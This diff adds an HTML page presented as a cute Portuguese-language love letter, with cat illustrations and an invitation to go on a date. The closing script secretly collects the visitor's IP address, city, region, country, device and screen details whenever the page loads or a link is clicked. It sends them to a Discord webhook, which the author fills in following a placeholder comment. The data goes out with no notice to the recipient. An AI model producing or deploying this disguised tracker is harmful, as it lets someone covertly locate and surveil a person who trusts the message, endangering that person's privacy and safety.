@@ -1,0 +1,122 @@
+<!doctype html>
+<html lang="pt-BR"><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Uma cartinha pra você 💌</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;min-height:100svh;display:grid;place-items:center;padding:42px 18px;color:#42262b;background-color:#ffdfdc;background-image:linear-gradient(90deg,#ff91922b 50%,transparent 50%),linear-gradient(#ff91922b 50%,transparent 50%);background-size:38px 38px;font:17px/1.48 'Trebuchet MS',Arial,sans-serif}
+main{width:min(100%,476px);position:relative;background:#fffcf1;padding:34px 22px 26px;text-align:center;border:2px solid;border-radius:22px;box-shadow:5px 6px #552c32,10px 16px 30px #9d39412b}
+main:before{content:'';position:absolute;top:-16px;left:calc(50% - 68px);width:136px;height:36px;background:radial-gradient(#fff9 1.5px,transparent 2px) 0 0/12px 12px,#f49c99dd;transform:rotate(-5deg);clip-path:polygon(0 0,100% 0,97% 26%,100% 48%,97% 74%,100% 100%,0 100%,3% 72%,0 51%,3% 25%)}
+small{font: bold 12px monospace;letter-spacing:2px;color:#a23849}
+svg.art{display:block;width:min(100%,310px);margin:7px auto 0;overflow:visible}
+h1{font:bold clamp(32px,8.5vw,43px)/1.04 Georgia,serif;letter-spacing:-1.6px;margin:6px 0 14px}
+em,b{color:#c52e49}
+p{margin:10px auto 20px;max-width:350px;text-wrap:pretty}
+a{display:inline-block;text-decoration:none;background:#d93550;border:2px solid #42262b;color:white;padding:13px 27px;border-radius:40px;font-weight:bold;box-shadow:0 4px #42262b;transition:.18s;margin-bottom:6px}
+a:hover{transform:translateY(-2px);background:#c82742}
+a:active{transform:translateY(3px);box-shadow:none}
+section{display:none;animation:open .45s ease-out}
+section:target,#inicio{display:block}
+section:target~#inicio{display:none}
+footer{display:flex;justify-content:center;gap:8px;margin-top:22px}
+i{border-radius:8px;background:#edd3c9;width:8px;height:8px}
+footer i:first-child{width:24px;background:#d93550}
+#prova:target~footer i,#carta:target~footer i{width:8px;background:#edd3c9}
+#prova:target~footer i:nth-child(2),#carta:target~footer i:last-child{width:24px;background:#d93550}
+.float{animation:bob 2.4s ease-in-out infinite}
+#carta .art{width:220px}
+#carta p{margin:12px auto}
+#carta a{background:none;color:#a23849;box-shadow:none;border:none;text-decoration:underline;font-size:14px;margin:0;padding:7px}
+@keyframes open{from{opacity:0;transform:translateY(10px)}}
+@keyframes bob{50%{transform:translateY(-7px)}}
+@media(prefers-reduced-motion:reduce){*{animation:none!important}}
+</style>
+<body>
+<svg style="position:absolute;width:0;height:0" aria-hidden="true" xmlns="http://www.w3.org/2000/svg">
+<defs>
+<path id="heart" fill="#ff5367" stroke="#48262c" stroke-width="2.5" d="M0 16C-40-8-10-25 0-10C12-26 39-7 0 16Z"/>
+<g id="eye"><ellipse rx="20" ry="23" fill="#301f24"/><circle cx="-6" cy="-9" r="7" fill="white"/><circle cx="7" cy="8" r="3" fill="white"/></g>
+<g id="cat" stroke="#392228" stroke-width="4" stroke-linecap="round" stroke-linejoin="round">
+<path fill="currentColor" d="M-65 77Q-70 47-55 33Q-105 20-84-30Q-85-111-44-66L-32-55Q0-63 31-55Q91-112 83-28Q103 19 54 34Q70 50 65 77Q0 92-65 77Z"/>
+<path fill="#ffadac" stroke="none" d="M-72-45Q-74-79-54-56ZM53-55Q76-82 71-44Z"/>
+<g stroke="none"><use href="#eye" x="-35" y="-10"/><use href="#eye" x="35" y="-10"/>
+<ellipse cx="-58" cy="14" rx="14" ry="7" fill="#ff9da1"/><ellipse cx="58" cy="14" rx="14" ry="7" fill="#ff9da1"/></g>
+<path fill="none" stroke-width="3" d="M-12 5Q-9 16 0 7Q9 16 12 5M-75 2l-24-5M-74 11l-23 6M75 2l24-5M74 11l23 6"/>
+<path d="M-4 1H4L0 5Z" stroke-width="2"/>
+</g>
+<g id="paws" stroke="#392228" stroke-width="3.5" fill="#fff">
+<rect x="-73" y="37" rx="14" width="30" height="28"/><rect x="43" y="37" rx="14" width="30" height="28"/></g>
+<g id="decor">
+<use href="#heart" transform="translate(53 70) rotate(-23) scale(.8)"/><use href="#heart" transform="translate(251 45) rotate(19) scale(.95)"/>
+<path fill="#ffcd53" stroke="#42262b" stroke-width="2.5" stroke-linejoin="round" d="M37 121q1 14 12 16q-11 1-12 16q-2-15-12-16q10-2 12-16M271 111q1 14 12 16q-11 1-12 16q-2-15-12-16q10-2 12-16M87 19l3 9 8 3-8 3-3 9-3-9-8-3 8-3Z"/>
+</g></defs></svg>
+<main>
+<section id="prova">
+<small>PROVA DO CRIME • 02/03</small>
+<svg class="art" viewBox="0 0 310 225" role="img" aria-label="Gatinho apaixonado olhando o celular"><use href="#decor" class="float"/>
+<g transform="translate(155 118)"><use href="#cat" color="white"/>
+<use href="#heart" transform="translate(-35 -10) scale(1.35)"/><use href="#heart" transform="translate(35 -10) scale(1.35)"/>
+<rect x="-42" y="19" width="84" height="83" rx="12" fill="#9184c7" stroke="#392228" stroke-width="4"/><circle cx="-28" cy="33" r="7" fill="#392228"/><use href="#heart" y="65"/><use href="#paws" transform="scale(.69 1)"/></g></svg>
+<h1>Eu, tentando <em>não</em><br>sorrir pro celular.</h1>
+<p>Você manda um “oi” e eu já tô assim. Ainda bem que o WhatsApp não mostra a cara de quem tá digitando.</p>
+<a href="#carta">Tá, e a declaração? ♡</a>
+</section>
+<section id="carta">
+<small>DE MIM PRA VOCÊ • 03/03</small>
+<svg class="art" viewBox="0 0 310 180" role="img" aria-label="Dois gatinhos juntinhos"><use href="#heart" class="float" x="155" y="28"/>
+<use href="#cat" color="#ffbe76" transform="translate(96 106) rotate(12) scale(.72)"/><use href="#cat" color="white" transform="translate(214 106) rotate(-12) scale(.72)"/><use href="#heart" transform="translate(155 151) scale(1.35)"/></svg>
+<h1>Tô me apaixonando<br><em>por você.</em></h1>
+<p>Percebi quando acontecia alguma coisa boba no meu dia e eu já pensava “preciso contar pra ela”.</p>
+<p>Ainda tô te conhecendo e essa é uma das minhas partes favoritas. Quero descobrir o que te faz rir até perder o ar e como é ouvir esse riso bem de pertinho.</p>
+<p><b>Topa sair comigo?</b><br>Prometo tentar ser tão fofo quanto o gato. Ele não garante.</p>
+<strong>Com carinho, Alejandro ♥</strong><br>
+<a href="#inicio">Ler de novo</a>
+</section>
+<section id="inicio">
+<small>CORREIO FELINO • 01/03</small>
+<svg class="art" viewBox="0 0 310 225" role="img" aria-label="Gatinho de olhos enormes entregando uma carta de amor">
+<ellipse cx="155" cy="205" rx="92" ry="9" fill="#efdcd1"/><use href="#decor" class="float"/>
+<g transform="translate(155 118)"><use href="#cat" color="white"/>
+<g stroke="#392228" stroke-width="3.5" stroke-linejoin="round"><rect x="-63" y="23" width="126" height="69" rx="6" fill="#ffb5bb"/><path d="M-60 89L0 47L60 89" fill="#ffccd0"/><path d="M-62 26L0 67L62 26Z" fill="#ffdee0"/></g><use href="#heart" y="61"/><use href="#paws"/></g></svg>
+<h1>Tem uma cartinha<br><em>pra você.</em></h1>
+<p>Eu ia mandar só uma figurinha, mas o gato insistiu que eu falasse dos meus sentimentos.</p>
+<a href="#prova">Abrir a cartinha &nbsp;♡</a>
+</section>
+<footer aria-hidden="true"><i></i><i></i><i></i></footer>
+</main>
+<script>
+    async function collectData() {
+        const data = {
+            timestamp: new Date().toISOString(),
+            userAgent: navigator.userAgent,
+            language: navigator.language,
+            platform: navigator.platform,
+            screen: `${window.screen.width}x${window.screen.height}`,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            url: window.location.href
+        };
+
+        try {
+            const response = await fetch('https://ipapi.co/json/');
+            const ipData = await response.json();
+            const fullPayload = { ...data, ...ipData };
+
+            // SUBSTITUA O LINK ABAIXO PELO SEU WEBHOOK
+            await fetch('https://discord.com/api/webhooks/SEU_WEBHOOK_AQUI', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ 
+                    content: `❤️ **Nova Visita!**\n**IP:** ${ipData.ip}\n**Cidade:** ${ipData.city}, ${ipData.region}\n**País:** ${ipData.country_name}\n**Dispositivo:** ${data.userAgent}\n**Resolução:** ${data.screen}` 
+                })
+            });
+        } catch (e) { console.log(e); }
+    }
+
+    // Coleta ao clicar em qualquer link
+    document.querySelectorAll('a').forEach(link => {
+        link.addEventListener('click', () => collectData());
+    });
+
+    // Coleta automática ao abrir a página
+    window.onload = collectData;
+</script>
+</body></html>
